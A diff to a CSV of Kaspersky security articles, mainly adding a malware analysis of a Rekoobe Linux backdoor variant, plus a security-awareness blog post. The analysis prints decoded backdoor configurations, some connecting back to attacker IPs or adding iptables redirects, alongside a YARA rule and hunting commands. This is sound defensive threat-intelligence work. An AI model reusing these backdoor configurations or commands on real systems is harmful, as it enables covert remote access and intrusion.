@@ -1,4 +1,527 @@
 ID,Story,Date,Category,Vendor,Source,Modules,Type,Title,Link,Context,Full Text,Source Type,Sources In Story,Text Status
+6b99cd2ff24d,6b99cd2ff24d,2026-12-18 08:00 UTC,"Attacks, Breaches & Threat Intel",Kaspersky,Securelist (Kaspersky),Endpoint Security,Article,A new Rekoobe variant seen in the wild,https://securelist.com/new-rekoobe-variant-linux-backdoor/122374/,"This is a clever approach: since banner grabbing or service detection on the malware’s listening port returns no results, because the artifact never sends data first and only...","Introduction
+
+During a recent incident response engagement, we at Kaspersky GERT spotted an interesting ELF (Executable and Linkable Format) artifact on a Linux system. Our analysis indicates that this malware is a new variant of Rekoobe, a Linux malware family based on the open-source backdoor Tiny SHell. The artifact waits for an attacker to connect on a port specified in its static configuration, allowing them to interact with the system via a shell, and to upload files to and download files from the compromised machine.
+
+Although the code base is well-known, the analyzed samples, including the ones discovered in public threat feeds, bring several additions that make them harder to find on a running system, including an XOR-encoded configuration, process argument spoofing, and functionality to disable core dumps and change their SELinux context (SELinux is a mandatory access control security module for Linux).
+
+In this article, we analyze this artifact and describe its capabilities. Finally, we provide guidance on how to detect this threat in your infrastructure.
+
+Triage
+
+Our analysis began by inspecting the hashes and characteristics of the artifact. As shown in the figure below, the artifact is an ELF 64-bit binary.
+
+File hashes and identification
+
+The file has moderate entropy across regions, meaning it is likely not packed with any common packer, such as UPX:
+
+Entropy analysis
+
+The ELF header analysis shows that the entry point address of the program is located at the virtual address 0x402110. The type EXEC shows that the binary is always loaded at the same address, and the number of section headers is 0, meaning that the section table was removed, probably to make disassembly harder.
+
+ELF header analysis
+
+The string analysis of the artifact reveals interesting patterns, including format strings, paths that indicate modifications of the process, command-line options, socket usage, and usage of a temporary file system:
+
+Interesting strings
+
+Below is a list of some of the strings mentioned:
+
+15ecf %u.%u.%u.%u
+
+15ee3 /proc/self/exe
+
+15f00 /usr/share/*
+
+15f0d %s/%s
+
+15f13 unknown
+
+15f1b %s %s %s %s %s
+
+15f31 %-16s %-18s %-18s %-18s
+
+15f62 cd %s
+
+15f69 break
+
+15f79 /var/run/%s.lck
+
+15f90 %-16s %-18s %-18s %-18s 0x%-4x
+
+15fb0 %41s %41s %41s %*s %*s %*s %*s %41s %*s %*s %*s
+
+15fe0 s:l:c:d:D:1e:E:X:TUSm:k:K:W:n:N:u:x:f:vV
+
+162be size=%um
+
+162c7 tmpfs
+
+Capability analysis shows that the artifact contains suspicious characteristics (e.g., obfuscated stackstrings) and is able to perform critical operations, such as reading and sending data from a client to a server, executing shell commands received from a socket, reading files, and encrypting data.
+
+Malware capabilities
+
+Command-line options
+
+To understand the program’s behavior, we proceeded with static analysis and reverse engineering. The first step was to confirm the main function of the program:
+
+Entry point and main function
+
+Inside the main function, the artifact calls getopt() to parse the accepted options, which are contained in one of the strings we described earlier.
+
+Call to getopt and the switch statement
+
+The switch statement that follows the getopt() call handles each option. In total, the artifact accepts 23 command-line options, summarized in the table below.
+
+Option
+
+Description
+
+Default value
+
+-l
+
+Listening mode. The following format is used: protocol:address:port:secret
+
+-c
+
+Connect-back mode, in which the artifact connects to the attacker (reverse shell)
+
+-f
+
+Relay mode
+
+-T, -U, -S
+
+Use TCP, UDP, or SCTP
+
+TCP
+
+-s
+
+Secret used to protect the communication
+
+-x
+
+Replace AES with a single-byte XOR with the given key
+
+AES
+
+-m
+
+Maximum size of a message
+
+1500
+
+-k
+
+Keep-alive interval
+
+60 seconds
+
+-W
+
+Timeout for network operations
+
+10 minutes
+
+-K
+
+Idle timeout for shell and relay sessions
+
+120 minutes
+
+-d
+
+Delay between connection attempts
+
+600 seconds
+
+-D
+
+Time before resolving the host name again
+
+24 hours
+
+-1
+
+Connect once and exit
+
+-n
+
+Directory used for the hidden tmpfs
+
+/usr/share/<random>
+
+-N
+
+Size of the tmpfs
+
+256 MB
+
+-u
+
+Name of the lock socket
+
+/var/run/<name>.lck
+
+-X
+
+Command executed at startup
+
+-e
+
+Command executed before each connection
+
+-E
+
+Command executed at the beginning of each cycle and on exit
+
+-v
+
+Accepted by the parser, but not implemented
+
+-V
+
+Print the version and exit
+
+Embedded configuration
+
+Before parsing the options, the program executes a function (FUN_004099b0) that receives a pointer to a data region in the binary:
+
+Data pointer passed to FUN_004099b0
+
+By inspecting this region in the artifact, we can see that it contains a block of data between two 0x55aa markers. This technique is typically used by malware that attempts to decode data for use at runtime. The repetition of some byte values (e.g., 0xd9 and 0x9a) suggests that the malware uses a simple encoding scheme.
+
+Encoded data between the 0x55AA markers
+
+By following the execution of FUN_004099b0, we reach a call to FUN_00409610, passing 0x200 bytes as an argument, which corresponds to the size of the previously mentioned marked region:
+
+Call to the decoding function
+
+This function decodes the block using XOR with the fixed value of 0xAA.
+
+XOR decoding routine
+
+With the key, we were able to decode the entire block:
+
+iscsistatd -l tcp:0.0.0.0:35895:2e10ed8b541a705934f4c70e18b2a840
+
+The decoded data is a complete command line. The first word (iscsistatd) is the name that the process will use. The -l option puts the artifact in listening mode with the following configuration:
+
+tcp: the protocol to use
+
+0.0.0: the address to listen on (all interfaces)
+
+35895: the port to use
+
+2e10ed8b541a705934f4c70e18b2a840: the secret used to protect the communication
+
+Since there is no remote address in the configuration, the attacker needs to connect to the compromised machine.
+
+We can also confirm the decoding via dynamic analysis using gdb (GNU Debugger). In the figure below, we inspect the bytes in memory before and after the decoding routine:
+
+Decoded bytes in dynamic analysis
+
+Interestingly, the function FUN_004099b0 contains a procedure to identify an environment variable named “O”, whose value starts with “O”. If these two conditions are met, the artifact only prints the decoded command line and exits (probably used for debugging purposes):
+
+Check for the “O” environment variable
+
+Configuration printed by the artifact
+
+Process masquerading
+
+The artifact then checks whether the environment variable __ is set. On the first execution, the variable is absent: the malware decodes the 0x200-byte block with FUN_00409610, as described above, and calls a helper (FUN_004098ac). The helper calls the setenv(""__"", text) function, truncates the text at the first space, resolves /proc/self/exe with readlink(), and calls the execvp() function on that path with the truncated text as the only argument:
+
+Re-execution with a different process name
+
+In the re-executed process, the variable is present. In this case, the artifact uses its content as the command line and overwrites it with zeros, so the configuration is cleared from the process environment. The result is a process named iscsistatd, with no additional parameters or signs of execution from a specific working directory. This technique is called argument spoofing.
+
+Process listing showing only the fake name
+
+Core dumps and SELinux tampering
+
+Before accessing the configuration, the artifact calls FUN_00408298 and FUN_00407f01, responsible for disabling core dumps and changing the SELinux context, respectively.
+
+Calls to FUN_00408298 and FUN_00407f01
+
+As shown in the figures below, the first function calls getrlimit() for RLIMIT_CORE, then sets its value to 0 with setrlimit(), effectively disabling the generation of core dumps that could be useful in revealing the artifact’s behavior.
+
+Core dumps disabled with setrlimit()
+
+After that, the malware checks whether /sys/fs/selinux/enforce or /selinux/enforce is present via FUN_00407f01. If so, it opens /proc/self/attr/current, which contains the security context of the process, and writes the first of two unconfined context strings; if the write fails, it tries the second. Writing to that file asks the kernel to change the calling process’s SELinux context. If the kernel accepts the request, the process runs in an unconfined domain, where SELinux applies almost no restrictions to it.
+
+SELinux context change
+
+Daemonization and hidden tmpfs
+
+After the initial setup and argument handling, a fork() system call is made; the parent process exits and the child process calls setsid() and chdir(""/""). It then closes file descriptors 0 to 1023. This is done to daemonize the process and prevent terminal output and hangs.
+
+Daemonization
+
+Immediately after closing the file descriptors, the malware calls FUN_00409e8d. This function continues only when the artifact is running as root and the kernel version does not start with 2.4. It selects a random directory inside /usr/share and creates a helper thread (FUN_0040a052), which calls FUN_00410b00. As shown in the figure below, this function calls unshare(CLONE_NEWNS) through syscall() (number 0x110), changes the mount propagation of / with the flags MS_REC and MS_SLAVE (0x84000), and mounts a tmpfs over the selected directory. The default size is 256 MB.
+
+unshare() and mount() calls
+
+The main function then formats the string /var/run/%s.lck with the program’s own name and passes it to FUN_0040fcb7.
+
+Lock socket formatting and creation
+
+This function calls the socket() system call to create an AF_UNIX socket, followed by bind() and listen(). The socket is created in the abstract namespace, so no file is left on disk. Since only one process can bind to this name, the artifact uses it as a lock to guarantee a single running instance.
+
+Creation of the AF_UNIX socket
+
+Network communication
+
+The malware then calls bind() and listen() using the address and port specified in the configuration (0.0.0.0:35895). For each connection returned by accept(), the artifact calls fork() and the new process executes the connection handler (FUN_0040e311). This function calls fork() again and the intermediate process exits.
+
+Listening socket and connection handling
+
+The connection handler function (FUN_0040e311) performs multiple operations, including key derivation for establishing an encrypted connection with the attacker. As shown in the capability analysis, the artifact uses AES and SHA-1. The key derivation is done by FUN_00402770 as shown below. It calculates the SHA-1 hash of the secret found in the configuration concatenated with a 20-byte salt that changes with every message. The first 128 bits of the result are used as the AES key, and the constants 0x36 and 0x5c are the inner and outer pads of an HMAC.
+
+Key derivation
+
+The first message of a session is validated by FUN_00403205. The artifact receives one message and compares its 16 bytes with a constant stored in the data segment at 0x6185d0: d0 43 d3 52 56 39 09 1b 40 6f 8f 6c 23 ea 77 05. If they match, it sends the same constant back to the attacker; otherwise the connection is closed. This is a clever approach: since banner grabbing or service detection on the malware’s listening port returns no results, because the artifact never sends data first and only answers a first message protected with the secret.
+
+Handshake validation
+
+The attacker must initiate communication; the malicious artifact stays in a listening state waiting for connections on the specified port. The figure below shows the main system calls performed during the initialization of the malware up to the listening state:
+
+Malware’s syscalls
+
+Supported commands
+
+After the handshake, the connection handler enters a loop that receives one byte and uses it as a command. To locate this code, we followed the references to openpty() until FUN_0040d1ed, which is called only inside a switch statement of FUN_0040e311. In the decompiled code, the switch uses the received byte minus 3, so case 0 corresponds to command 3. The screenshot and the table below show the cases and the commands supported by the artifact, respectively:
+
+Command switch
+
+Command
+
+Function
+
+Description
+
+3, 4
+
+FUN_0040a1f5
+
+Collects information about the system (kernel version, network interfaces, routing table, process IDs, and the version of the artifact)
+
+5
+
+Inside the handler
+
+Sends SIGUSR1 (user-defined signal) to a process. It is only useful in connect-back mode
+
+6
+
+Inside the handler
+
+Returns the received data (connection test)
+
+7
+
+FUN_0040b1b5
+
+Sends a file from the machine to the attacker
+
+8
+
+FUN_0040b746
+
+Receives a file from the attacker, setting its permissions and timestamps with chmod() and utime()
+
+9
+
+FUN_0040aca6
+
+Connects to another host and relays the traffic (pivoting)
+
+10
+
+FUN_0040bd4a
+
+Opens a raw socket (AF_PACKET) on a network interface, with optional promiscuous mode, to capture and inject packets
+
+11
+
+FUN_0040d1ed
+
+Executes a shell or a single command
+
+12
+
+Inside the handler
+
+Ends the session
+
+The function FUN_0040d1ed (command 11, which is case 8, since 11 − 3 = 8) is responsible for the shell. It creates a pseudo-terminal with openpty(). If the command is empty, an interactive bash shell is executed with the options --noprofile and --norc; otherwise the command is executed with /bin/sh -c. When /bin/sh is not available, /bin/busybox is used instead.
+
+Shell execution
+
+Before executing the shell, the function builds a new set of environment variables. Among them are HISTFILE=/dev/null and an empty PROMPT_COMMAND, which prevent commands from being logged.
+
+Environment variables built on the stack
+
+Similar samples and configuration extraction
+
+We found various samples in the wild with similar configurations. We developed the following Python script to identify and extract their configurations. It enables defenders to inspect suspicious files related to this Rekoobe variant and identify the target process it tries to mimic. Please note that variants found after the publication of this article may require further modifications for the script to work.
+
+#!/usr/bin/env python3 import re import sys data = open(sys.argv[1], ""rb"").read() found = False for m in re.finditer(rb""\x55\xaa(?=[^\x00])"", data): blob = data[m.end():m.end() + 0x200] if data[m.end() + 0x200:m.end() + 0x202] != b""\x55\xaa"": continue enc = blob.split(b""\x00"", 1)[0] cfg = bytes(b ^ 0xAA for b in enc) if not cfg or not all(32 <= c < 127 for c in cfg): continue found = True text = cfg.decode() print(f""offset : 0x{m.start():x}"") print(f""cmdline : {text}"") if not found: print(""no embedded config found"")
+
+The following configurations were identified. Since each sample uses a unique configuration, hunting for these names alone is not a comprehensive approach:
+
+dmisp -p 443 -s 6e1e4094c9ac41f589625f590f3f2d1b -t 194.233.171.63 -d 1140
+
+rpcbin -l tcp:0.0.0.0:8958:120003feb248a00cf323b661786aa587
+
+iscsistatd -l tcp:0.0.0.0:35895:2e10ed8b541a705934f4c70e18b2a840
+
+picl -p 4040 -s a23e0bbca9fbbdf7ef89e2601138cfea
+
+/sbin/auditd -s D2jM4jKzZztE -l 49413 -X 'sleep 120 ; /sbin/iptables -t nat -I PREROUTING 1 -p tcp --sport 1007:1010 -j REDIRECT --to-port 49413 ; /sbin/iptables -I INPUT_imunify360 1 -p tcp --sport 1007:1010 --dport 49413 -j ACCEPT'
+
+nscd -c tcp:172.105.131.142:443:629cf77e0f29841d2e2ef9d093e8ec30 -d 938 -u /usr/sbin/nscd.lock
+
+rpcbind -c tcp:95.179.148.90:443:b6101b08f4014c30b18ae99d7ecff542 -d 600
+
+nsc -p 7110 -s bbb7236bbf57c2ccfab767fe1107fe15
+
+Detecting and terminating Rekoobe in your environment
+
+We developed the following YARA rule for detecting this Rekoobe variant in Linux systems. The rule relies on cleartext strings and hexadecimal patterns. In addition, it was designed to identify both files on disk and running processes.
+
+rule Rekoobe_Variant { meta: description = ""Tiny SHell-derived Linux backdoor"" author = ""Kaspersky Global Emergency Response Team (GERT)"" strings: $opt = ""s:l:c:d:D:1e:E:X:TUSm:k:K:W:n:N:u:x:f:vV"" ascii $fmt1 = ""%64[^:]:%64[^:]:%u:%64[^:]:%u:%128[^:]"" ascii $fmt2 = ""%41s %41s %41s %*s %*s %*s %*s %41s %*s %*s %*s"" ascii $lck = ""/var/run/%s.lck"" ascii $se1 = ""system_u:system_r:unconfined_service_t:s0-s0:c0.c1023"" ascii $se2 = ""/proc/self/attr/current"" ascii $glob = ""/usr/share/*"" ascii // constant used in the auth handshake $chal = { D0 43 D3 52 56 39 09 1B 40 6F 8F 6C 23 EA 77 05 } // unshare(CLONE_NEWNS) --> mov esi,0x20000 ; mov edi,0x110 ; mov eax,0 ; call syscall $unsh = { BE 00 00 02 00 BF 10 01 00 00 B8 00 00 00 00 E8 } // config decoder --> xor eax,0xFFFFFFAA ; mov [rdi],al $xor = { 83 F0 AA 88 07 } condition: ( // file on disk uint32(0) == 0x464C457F and filesize < 500KB and ( $opt or $chal or ( 4 of ($fmt*, $lck, $se*, $glob) and ( $unsh or $xor ) ) ) ) or ( // running process not defined filesize and $opt in (0x400000..0x600000) and ( $chal in (0x600000..0x800000) or $unsh in (0x400000..0x600000) or $xor in (0x400000..0x600000) ) ) }
+
+The rule can be used to hunt for the artifact across the infrastructure by scanning all running processes:
+
+# for pid in $(ps -e -o pid=); do yara -s <rule.yar> ""$pid"" 2>/dev/null; done
+
+Once a process is identified, the commands below show its information, the original malware file, and the listening port. From a DFIR perspective, consider saving a copy of /proc/<PID>/exe for later malware analysis before killing the process. Preferably, compress the copy into an archive protected with the password “infected“. Use the kill command to terminate the main process and any associated processes identified by the YARA rule:
+
+# ps aux | grep -i <process_name or PID> # ls -l /proc/<PID>/exe # netstat -nlp | grep -i <process_name> # kill -9 <PID>
+
+Since the artifact has no persistence of its own, we also recommend checking additional files modified by the threat actor to maintain persistence, and performing incident response to identify the full scope of the compromise. These include:
+
+/etc/crontab, /etc/cron.d/ and /var/spool/cron/
+
+systemd unit files (/etc/systemd/system/, /usr/lib/systemd/system, ~/.config/systemd/user/)
+
+RC scripts (/etc/rc.local, /etc/rc.d/, /etc/rc.local.d/, /etc/init.d/)
+
+Victimology and attribution
+
+Based on the characteristics of the identified artifacts, they appear to be variants of the open-source Tiny SHell backdoor and the Rekoobe malware. Rekoobe supports reverse shell and bind shell modes, file uploads and downloads, as well as command execution. It also protects C2 communication using authentication and encryption routines such as HMAC-SHA1 and AES-128, with configurations often XOR-encoded.
+
+Another characteristic of Rekoobe is disguising itself as a legitimate process. Previous versions were reported to use /bin/bash and were also deployed alongside the Syslogk Linux kernel rootkit. Rekoobe malware has also been linked to intrusions into servers and to espionage campaigns.
+
+Using public threat intelligence, we were able to identify detections of this malware in the countries shown in the chart below.
+
+Share of Rekoobe and Tiny SHell samples by country, 2025–2026 (download)
+
+Rekoobe is known to be used by APT31. However, since it is derived from open-source software, other threat actors may also use it during their attacks.
+
+Conclusion
+
+The analyzed samples show that a small and well-known code base can still be turned into a stealthy tool. The artifact does not exploit anything by itself, but it hides its configuration, its process name and arguments, and its working directory, and it responds only to someone who knows the secret. For defenders, this means that looking at process names or open ports alone is not enough. Scanning the memory of running processes with the YARA rule provided above, extracting the configuration of any sample found, and investigating how the artifact was started are the most effective ways to identify this threat.
+
+Kaspersky products detect Rekoobe and its variants with the following verdicts: HEUR:Backdoor.Linux.Rekoobe.gen, HEUR:Backdoor.Linux.TinyShell.a and HEUR:Trojan.Linux.Agent.gen.
+
+MITRE ATT&CK mapping
+
+The table below presents the MITRE ATT&CK TTPs identified for this malware.
+
+Tactic
+
+Technique
+
+Technique ID
+
+Execution
+
+Command and Scripting Interpreter: Unix Shell
+
+T1059.004
+
+Stealth
+
+Masquerading: Overwrite Process Arguments
+
+T1036.011
+
+Stealth
+
+Hide Artifacts: Ignore Process Interrupts
+
+T1564.011
+
+Stealth
+
+Obfuscated Files or Information: Encrypted/Encoded File
+
+T1027.013
+
+Stealth
+
+Deobfuscate/Decode Files or Information
+
+T1140
+
+Defense Impairment
+
+Disable or Modify Tools
+
+T1685
+
+Defense Impairment
+
+Prevent Command History Logging
+
+T1690
+
+Command and Control
+
+Encrypted Channel: Symmetric Cryptography
+
+T1573.001
+
+Command and Control
+
+Non-Standard Port
+
+T1571
+
+Exfiltration
+
+Exfiltration Over C2 Channel
+
+T1041
+
+Indicators of compromise
+
+Hashes
+
+b1862e1f31e79fa2388da314f50146761e3a7b64
+
+95cac022787ff610c593d4cf5f903e49f3e4d1da
+
+284e8a0b6b8d5bd7fd657fbe011137914ec1fb61
+
+517a4f1c197b1c757df23a57b85562dd07e13d4e
+
+3f6f9c376c6049131374aaaf2518c91db28501a8
+
+a7a1b6191ca1c39111bc6381e2c9003d38918bcf
+
+86ac9177d8cd0bd02b4a3b010a528c8f4db9d586
+
+254fb4f4ebb48d779dad37c672e26a6b9a67bbf8
+
+ebb9f634ae7fec9b4627b7d33479ea802454e661
+
+2c659f552f54428dc6bc8c7212741e897344b7a0
+
+6f01cd49c559ff36f86ddb79d1833f591f81c9ea",first-party,1,full
 330c600b8a5d,330c600b8a5d,2026-12-17 14:28 UTC,"Attacks, Breaches & Threat Intel",Kaspersky,Securelist (Kaspersky),Endpoint Security; File Security; Email and Collaboration Security; Mobile Security,Article,Threat landscape for industrial automation systems. Q3 2026,https://securelist.com/industrial-threat-report-q3-2026/122383/,"Overall, threat indicators in the region increased in all categories, except malicious scripts and phishing pages, worms, and malware for AutoCAD","All threats
 
 In Q3 2026, the percentage of ICS computers on which malicious objects were blocked increased slightly and reached 19.17%. The figures for 2026 are still lower than in the previous four years.
@@ -158,6 +681,57 @@ The percentage of ICS computers on which threats from network folders were block
 Over the quarter, the percentage of ICS computers on which threats from network folders were blocked increased most in East Asia (by 0.006 pp – to 0.116%). This region has traditionally led these rankings by a wide margin over other regions. Among the selected industries in the region, the highest rate of threats from network folders was in the manufacturing industry (0.258%).
 
 For more information on industrial threats, see the full version of the report.",first-party,1,full
+aac4aad75168,aac4aad75168,2026-12-17 10:52 UTC,General Security News,Kaspersky,Kaspersky Blog,Phishing Simulations; Email and Collaboration Security; Endpoint Security; Identity Security Posture Management,Article,How a culture of security awareness saves businesses money | Kaspersky official blog,https://www.kaspersky.com/blog/security-awareness-saves-money/58913/,Attackers don’t need to break through every defense — it’s enough to find one weak behavioral link and exploit that,"The FaceStealer hacking campaign, which came to light in November, netted the attackers US$400 million in cryptocurrency. Under various pretexts, the attackers invited people to video conferences and secretly recorded them. Next, on behalf of an initial victim, they invited one of the latter’s colleagues or acquaintances. That colleague/acquaintance (who was the real target) was shown the earlier recording — altered with deepfake technology to suit the attackers’ needs. At some point, the hackers claimed there was some technical problem and asked the target to click a link that supposedly contained a fix. A link from someone you know well — who’s on a video call with you at that very moment — hardly looks suspicious. In reality, the “update” file infected the victim’s computer with malware, which stole cryptocurrency-wallet data and credentials for videoconferencing accounts. As a result, the target’s account and identity became yet another tool in the scammers’ arsenal.
+
+FaceStealer mainly targeted individuals in the cryptocurrency and Web3 sectors, as well as open-source software developers. But the attackers could just as easily have scammed employees of large organizations. No matter how much businesses increase their investment in security technology, people’s behavior patterns barely change at the organizational level. In this post, we explain why this happens, and how to build a culture of security awareness: from diagnosing gaps to continuous improvement that makes secure behavior the default.
+
+Why security is often illusory
+
+Among the foundations of cyber-resilience is a category known as people and culture. But to strengthen security effectively in this area, it’s necessary to break the category down into several dimensions: employee behavior, management’s stance on security, how deeply security is integrated into processes, and technological readiness. Otherwise, it’s tempting to judge results by a single metric — most likely the best-looking one. As a result, it’s nearly impossible to see the big picture.
+
+A manager may be very alert to phishing emails, but that doesn’t mean the company has a strong cyberculture, since, at the same time, an employee might be uploading files with confidential data to a personal cloud account to finish some work at home. The same logic applies to an attack on the organization as a whole. Attackers don’t need to break through every defense — it’s enough to find one weak behavioral link and exploit that. That’s why the maturity of a cyberculture depends on the weakest element in the system rather than on the average level. And the best way to start reducing human risk is by diagnosing the company’s weak spots.
+
+How to build a culture of security awareness
+
+Many companies mistakenly equate security awareness with having employees complete a training course. An employee clicks through a set of slides, answers test questions, gets a Completed status — and then everything goes on as before. This model merely imitates compliance: employees know which answer to choose on a test, but in a real inbox, a carefully forged “urgent request from the CEO” still makes them lower their guard. Truly secure behavior only takes hold once it becomes second nature. There are five steps to get there.
+
+Step 1. Identify needs
+
+Those responsible for staff training often buy a random security course and then report that employees have completed it. But before sending out any training content, it’s vital to determine which of the organization’s needs it should address. In particular, it’s important to understand which employees are most at risk, which behaviors to correct first, and how to make the changes feel as natural as possible.
+
+Step 2. Set goals
+
+Goals should be measurable and tied to business outcomes. Here are some example goals:
+
+“The share of employees who fall for simulated phishing campaigns of varying complexity should not exceed 5%”
+
+“More than 50% of employees regularly use the Report Phishing plug-in to alert the security team to suspicious emails”
+
+Step 3. Implement changes
+
+At this stage, it’s important to remember that employee training doesn’t work in a vacuum. The best results come from companies that pair it with other measures for building a cyberculture.
+
+Build interest in security. Internal updates, newsletters, and meetings with management will all help employees think more often about the security of their own data and the company’s systems. For example, workshops on information security risks can be held, and stories on the internal portal about the most security-aware employees can be published along with case studies of successfully prevented incidents.
+
+Integrate secure behavior into workflows. Security checklists built into project kickoff, procurement, and release processes help blend security into daily work, as do clear instructions in visible places (“What to do if you lose your phone”, “Who to call about a suspicious email”), and a password manager set up for every employee. For new hires, we recommend going beyond a formal sign-off on security policies, and giving them a briefing and a basic security awareness course right away. What’s also needed are clear instructions explaining which corporate tools employees can use for work and communication.
+
+Raise awareness. A good quality training program comes in handy here, with lessons, tests, interactive formats, and regular simulations of real-life attack scenarios. It’s also worth coordinating training with HR or learning and development: they understand employees’ attitudes and ways of thinking and can help make the process more effective.
+
+It’s important to build a single ecosystem where every element reinforces the others, so that secure behavior eventually becomes a habit and employees are motivated to think about whether their actions could harm the company.
+
+Step 4. Evaluate results
+
+Pull together all the metrics, feedback, incident statistics, and ROI data in one place to see how to improve the program. Analyze not only process metrics (how many employees completed the course, how many tests were passed), but also behavioral ones: whether the share of suspicious email reports has changed, whether policy violations have become less frequent, and whether the number of human-factor incidents has gone down. These are the metrics that show whether the organization is moving toward its target level of cyberculture.
+
+Step 5. Improve
+
+It’s important to regularly review metrics, update content, and adjust the strategy. That’s not because earlier approaches were wrong: attackers’ methods, employees’ ways of working, and the makeup of the organization all keep changing. Training content that was effective three years ago may be out of touch with real work scenarios today.
+
+Why all this matters
+
+The ultimate goal of security awareness culture is to enable employees to instinctively sense that something is off when a new attack vector appears, and to know how to report the threat and whom to contact without waiting for an email announcement from the security team. This takes time, patience, and leadership’s willingness to redefine security from a compliance burden to the company’s standard way of operating.
+
+If the results of the last security training were nothing more than completion percentages, it’s time to rethink your approach. Start by diagnosing behavioral gaps with the free trial of the Kaspersky Automated Security Awareness Platform. The platform also includes a Cybersecurity Culture module, which offers a structured self-assessment tool and a detailed methodology for building such a culture in a company.",first-party,1,full
 57d1a867930a,57d1a867930a,2026-12-16 08:00 UTC,"Attacks, Breaches & Threat Intel",Kaspersky,Securelist (Kaspersky),AI Security; Endpoint Security; Threat Intelligence; Code Security,Article,Pickle attacks: how threat actors use AI models and PyInstaller for stealthy code execution,https://securelist.com/python-pickle-exploitation/122317/,"First, pickle is part of Python’s standard library, so developers don’t need to add third-party dependencies, and integrating it into any project is straightforward","The pickle serialization format is popular with Python developers for good reason. First, pickle is part of Python’s standard library, so developers don’t need to add third-party dependencies, and integrating it into any project is straightforward. It can also serialize virtually any object in a Python application: from simple numbers and strings to complex custom classes, abstract syntax trees, and graphs. That versatility makes pickle useful for quickly saving intermediate results, caching data, and sharing state across processes and machines.
 
 Under the hood, pickle uses a stack machine. It writes a sequence of instructions, or operations, to a file. During deserialization, those instructions are executed to reconstruct the original objects in memory. Each instruction specifies an action, such as creating an object, setting a reference, or calling a method. This lets pickle rebuild even Python’s most exotic dynamic constructs without an explicit data schema.
@@ -2848,179 +3422,3 @@ analyze reviews and identify recurring product issues;
 tailor your search to stores in your country.
 
 * Discounts of up to 45% until December 6, 2026, then up to 40% until December 31, 2026.",first-party,1,full
-86018698a648,86018698a648,2026-11-25 09:00 UTC,"Attacks, Breaches & Threat Intel",Kaspersky,Securelist (Kaspersky),Mobile Security; Endpoint Security,Article,How to protect against preinstalled Android malware,https://securelist.com/tr/how-to-protect-against-preinstalled-android-malware/122093/,"The latest Triada versions have two key distinguishing features: the ability to inject malicious functionality into any app on the device, system or user-installed, and a...","Introduction
-
-Preinstalled malware on mobile devices is a major threat to user security and privacy. When we buy a new smartphone or tablet, we expect it to be ready to use and secure right out of the box. In some cases, however, devices ship with malware already on them. Such malware can do almost anything: display ads, collect personal data and credentials, track user activity, and more. Preinstalled malware can also turn the infected device into a tool for fraud, such as stealing credit card numbers or other sensitive information, causing financial loss and reputational damage.
-
-We’ve previously reported cases where users bought smartphones on marketplaces with malware already preinstalled. Over the past few months, however, several large organizations have encountered malware embedded in the firmware of mobile devices. The specific risks to corporate security depend on how the devices are used and on the company’s line of business. But because the Trojan sits in the device firmware, any app can be compromised, and the potential damage is hard to overstate. This post looks at the current landscape of preinstalled threats on mobile devices, the risks they pose to corporate users, and available countermeasures, including Kaspersky solutions.
-
-Landscape of preinstalled threats
-
-The total number of devices with malicious code found in their firmware or system apps keeps growing. According to Kaspersky Security Network, the number of such devices detected each month has increased more than 2.5-fold over the past year.
-
-Monthly number of Android devices with preinstalled malware detected by Kaspersky solutions, November 2025 — October 2026 (download)
-
-Several malware families are known to spread through firmware and system apps, the most common being Keenadu and Triada. According to our data, one or another of these two families was found on 88% of infected devices in the first ten months of 2026.
-
-The Triada backdoor (Backdoor.AndroidOS.Triada) was discovered ten years ago and has remained popular with attackers ever since. Early versions of the malware actively exploited Android vulnerabilities to gain root access and the privileges they needed. At that time, Triada was often distributed as a regular app. Over time, however, Android introduced tighter restrictions, and attackers now mostly use the preinstalled version of this backdoor. Throughout 2026, users encountered about twenty markedly distinct variants. The most common ones were Backdoor.AndroidOS.Triada.ag and Backdoor.AndroidOS.Triada.z. The latest Triada versions have two key distinguishing features: the ability to inject malicious functionality into any app on the device, system or user-installed, and a modular architecture that lets attackers tailor the malware to their current targets with additional payloads. Known modules can steal credentials for messaging and social media apps, intercept calls and text messages, replace links in browsers, siphon off cryptocurrency, and run a reverse proxy on the infected device. It’s worth stressing that by loading additional modules, attackers get virtually unlimited capabilities.
-
-Keenadu is another preinstalled backdoor we discovered, which appeared relatively recently. The earliest known firmware version that contains this malware dates back to 2023. Even so, the number of devices infected with Keenadu is considerable: according to our data, more than 220,000 devices were infected in the first ten months of 2026.
-
-Keenadu is similar to Triada in many ways, especially in its main architectural feature: once it’s on a device, attackers can download additional modules with any functionality and inject them into target apps. In most known Keenadu attacks, the malware was used for ad fraud, in particular to generate fake clicks. Technically, however, it can perform any action on the infected device. Notably, on first contact with the C2 servers, the backdoor versions we analyzed received a command to activate after about two and a half months. Until then, the malware showed no activity. This is probably meant to give the device owner time to install all the apps they need and settle into daily use, and to make the compromise harder to detect.
-
-Other families of preinstalled malware exist, although they’re less common than Triada and Keenadu. They include Dwphon, Vo1d, and BADBOX. Their functionality is generally similar: mostly ad fraud and traffic redirection. Note that most cases involve phones and tablets, but preinstalled backdoors also threaten other types of devices. For example, Dwphon has turned up in the firmware of children’s smartwatches, and Vo1d samples in TV box firmware.
-
-Corporate environment
-
-We first saw an organization, rather than a home user, encounter preinstalled malware several years ago. That case involved the Dwphon malware. Over the past year, however, we’ve received more and more reports from different customers. In less than a year, several large organizations have come to us with the same request. After installing Kaspersky Endpoint Security for Android on brand-new, out-of-the-box devices, they saw detections of Keenadu or Triada and asked us to confirm that those detections were genuine.
-
-Note that when we talk about corporate threats, we mean the Corporate Owned, Business Only (COBO) and Corporate Owned, Personally Enabled (COPE) usage scenarios, where the employee’s device belongs to the organization. The difference between these models is that COBO doesn’t allow personal use of the device (and usually blocks it at the software level). With COPE, the organization controls global settings but allows free personal use and, in some cases, even installation of third-party apps. By corporate environment, we mean primarily the setup with centralized procurement, where an organization buys all the devices it needs (hundreds, thousands, or even tens of thousands) for uniform use. This post doesn’t cover infections under the Bring Your Own Device (BYOD) model, where employees use infected personal devices they bought themselves to access company resources or for work communications.
-
-Preinstalled malware appears on a new device as a result of a supply chain attack. Devices can be manufactured and flashed in different places. Likewise, different parties in the production process can create the firmware and prepare it for the device. Malicious code typically gets onto a device in one of three ways:
-
-The manufacturer installs the malware deliberately: the attackers control the entire production process and either sell infected devices cheaply under an obscure brand name or, conversely, pose as a well-known manufacturer, damaging that company’s reputation.
-
-A legitimate brand that makes the final device receives malicious firmware from a contractor acting in bad faith.
-
-A legitimate manufacturer builds the firmware in-house, but the build relies on an already infected base or code component. Here, no one directly involved in manufacturing knows the production chain has been compromised.
-
